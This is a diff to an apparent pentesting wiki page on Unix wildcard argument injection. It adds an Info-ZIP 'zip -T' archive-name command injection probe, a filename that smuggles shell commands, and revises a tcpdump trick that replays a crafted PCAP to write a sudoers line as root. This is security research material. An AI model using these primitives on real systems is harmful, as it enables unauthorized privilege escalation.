@@ -4,7 +4,9 @@
 
 > Wildcard (aka *glob*) **argument injection** happens when a privileged script runs a Unix binary such as `tar`, `chown`, `rsync`, `zip`, `7z`, … with an unquoted wildcard like `*`.  
 > Since the shell expands the wildcard **before** executing the binary, an attacker who can create files in the working directory can craft filenames that begin with `-` so they are interpreted as **options instead of data**, effectively smuggling arbitrary flags or even commands.<sup>[[6]](#references)</sup>
-> This page collects the most useful primitives, recent research and modern detections for 2023-2025.
+> This page collects useful primitives and recent research through 2026.
+
+For privileged-job discovery, see [cron and systemd timers](../processes-crontab-systemd-dbus/cron-and-systemd-timers.md). For daemon-specific rsync exposure, see [pentesting rsync](../../network-services-pentesting/873-pentesting-rsync.md).
 
 ## chown / chmod
 
@@ -107,7 +109,24 @@ This survives `-- *` because the 7-Zip CLI explicitly accepts both regular filen
 
 ## zip
 
-Two very practical primitives exist when an application passes user-controlled filenames to `zip` (either via a wildcard or by enumerating names without `--`).<sup>[[2]](#references)[[3]](#references)</sup>
+### Archive-name injection in Info-ZIP `zip -T`
+
+A separate sink exists when a privileged wrapper **tests an attacker-named archive** with `zip -T`, even if the wrapper passes that name as one quoted argument and never expands `*`. Affected Unix Info-ZIP builds interpolate the archive pathname into the command used to invoke the tester. Shell metacharacters in the archive's **filename**, not an archive entry and not an injected `-TT` option, can then execute under the wrapper's identity.<sup>[[19]](#references)[[20]](#references)</sup>
+
+Check the installed package's patch status: Debian fixed this in `zip` 3.0-16, and vendor backports may use a different version. The macOS `zip` build was not affected in the original report.<sup>[[19]](#references)[[21]](#references)</sup>
+
+In a disposable test directory on an affected build, this benign probe creates an archive whose literal filename contains shell syntax, then asks `zip -T` to test it. The marker file demonstrates that the tester command was interpreted by a shell; it does **not** require control of the archive's contents beyond creating a valid archive.<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+printf 'test\n' > input.txt
+zip "';id >marker;'.zip" input.txt
+zip -T "';id >marker;'.zip"
+cat marker
+```
+
+### Option-looking member filenames
+
+Two other practical primitives exist when an application passes user-controlled filenames to `zip` (either via a wildcard or by enumerating names without `--`). These require control of arguments passed as *members* rather than the archive pathname.<sup>[[2]](#references)[[3]](#references)</sup>
 
 - RCE via test hook: `-T` enables “test archive” and `-TT <cmd>` replaces the tester with an arbitrary program (long form: `--unzip-command <cmd>`). If you can inject filenames that start with `-`, split the flags across distinct filenames so short-options parsing works.<sup>[[2]](#references)[[3]](#references)</sup>
 
@@ -260,10 +279,10 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- Arbitrary-content write by replaying a crafted PCAP via `-r` (e.g., to drop a sudoers line).<sup>[[3]](#references)[[18]](#references)</sup>
+- PCAP-structured write by replaying a crafted capture via `-r`. The `-w` output includes binary PCAP headers, so it is **not** a general exact-byte arbitrary write. A text consumer such as sudoers may still accept a later payload line despite rejecting the header as invalid syntax; verify that consumer behavior before relying on the write.<sup>[[3]](#references)[[18]](#references)</sup>
 
 <details>
-<summary>Create a PCAP that contains the exact ASCII payload and write it as root</summary>
+<summary>Replay a PCAP with an embedded sudoers line</summary>
 
 ```bash
 # On attacker box: craft a UDP packet stream that carries the target line
@@ -275,6 +294,7 @@ cat sudoers | nc -u 127.0.0.1 9001; kill %1
 sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -r sudoers.pcap -w /etc/sudoers.d/1111-aaaa \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
+# The output begins with PCAP bytes; validate the target parser before using it.
 ```
 
 </details>
@@ -288,6 +308,8 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 ```
 
 ---
+
+
 
 ## References
 
@@ -309,5 +331,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 - [16] [Git configuration documentation](https://git-scm.com/docs/git-config)
 - [17] [OpenBSD `scp` manual](https://man.openbsd.org/scp)
 - [18] [tcpdump(8) manual](https://man7.org/linux/man-pages/man8/tcpdump.8.html)
-
+- [19] [Harry Sintonen - Info-ZIP test option command injection](https://sintonen.fi/advisories/infozip-test-option-command-injection.txt)
+- [20] [oss-security - Info-ZIP test option command injection disclosure](https://www.openwall.com/lists/oss-security/2026/08/14/1)
+- [21] [Debian - Info-ZIP command injection fix](https://sources.debian.org/data/main/z/zip/3.0-16/debian/patches/fix-command-injection.patch)
 {{#include ../../banners/hacktricks-training.md}}
